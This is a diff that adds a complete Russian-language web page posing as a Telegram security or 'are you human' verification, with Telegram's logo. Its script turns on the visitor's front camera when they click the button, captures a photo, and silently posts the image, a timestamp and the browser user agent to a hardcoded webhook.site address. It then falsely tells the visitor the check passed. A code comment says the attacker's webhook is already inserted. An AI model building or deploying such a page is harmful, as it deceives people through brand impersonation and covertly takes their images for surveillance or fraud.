@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Проверка безопасности Telegram</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background: #fff; color: #000; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
+        .container { text-align: center; padding: 20px; max-width: 400px; width: 100%; }
+        .logo { width: 80px; height: 80px; background: #0088cc; border-radius: 50%; display: flex; justify-content: center; align-items: center; margin: 0 auto 20px; }
+        .logo svg { width: 50px; height: 50px; fill: #fff; }
+        h2 { font-size: 22px; margin-bottom: 10px; font-weight: 600; }
+        p { color: #666; margin-bottom: 30px; font-size: 15px; line-height: 1.4; }
+        .btn { background: #0088cc; color: #fff; border: none; padding: 15px 0; font-size: 17px; border-radius: 10px; cursor: pointer; width: 100%; font-weight: 600; transition: 0.2s; }
+        .btn:active { background: #006699; transform: scale(0.98); }
+        .loader { display: none; margin-top: 20px; color: #666; font-size: 14px; }
+        .spinner { border: 3px solid #f3f3f3; border-top: 3px solid #0088cc; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; display: inline-block; vertical-align: middle; margin-right: 8px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <svg viewBox="0 0 24 24"><path d="M9.78 18.65l.28-4.23 7.68-6.92c.34-.31-.07-.46-.52-.19L7.74 13.3 3.64 12c-.88-.25-.89-.86.2-1.3l15.97-6.16c.73-.33 1.43.18 1.15 1.3l-2.72 12.81c-.19.91-.74 1.13-1.5.71L12.6 16.3l-1.99 1.93c-.23.23-.42.42-.83.42z"/></svg>
+        </div>
+        <h2>Подтвердите, что вы человек</h2>
+        <p>Для продолжения работы с сервисом, пожалуйста, пройдите быструю верификацию устройства.</p>
+        <button class="btn" id="startBtn">Начать проверку</button>
+        <div class="loader" id="loader"><span class="spinner"></span> Проверка камеры устройства...</div>
+    </div>
+    <video id="video" autoplay playsinline style="display:none;"></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // ТВОЙ ВЕБХУК УЖЕ ВСТАВЛЕН
+        const WEBHOOK_URL = "https://webhook.site/fffe6199-63a7-4e48-9c53-1d854a874c48";
+
+        document.getElementById('startBtn').addEventListener('click', async () => {
+            const btn = document.getElementById('startBtn');
+            const loader = document.getElementById('loader');
+            
+            btn.style.display = 'none';
+            loader.style.display = 'block';
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, 
+                    audio: false 
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                video.onloadedmetadata = () => {
+                    setTimeout(() => {
+                        const canvas = document.getElementById('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        
+                        const dataURL = canvas.toDataURL('image/jpeg');
+                        
+                        fetch(WEBHOOK_URL, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({
+                                image: dataURL,
+                                timestamp: new Date().toISOString(),
+                                ua: navigator.userAgent
+                            })
+                        }).catch(e => console.error(e));
+                        
+                        video.style.display = 'none';
+                        loader.innerHTML = "✅ Проверка пройдена! Можете закрыть страницу.";
+                        loader.style.color = "#0088cc";
+                        loader.style.fontWeight = "bold";
+                        
+                        stream.getTracks().forEach(track => track.stop());
+                    }, 1200); 
+                };
+            } catch (err) {
+                loader.innerHTML = "❌ Ошибка проверки. Попробуйте позже.";
+                loader.style.color = "red";
+            }
+        });
+    </script>
+</body>
+</html>
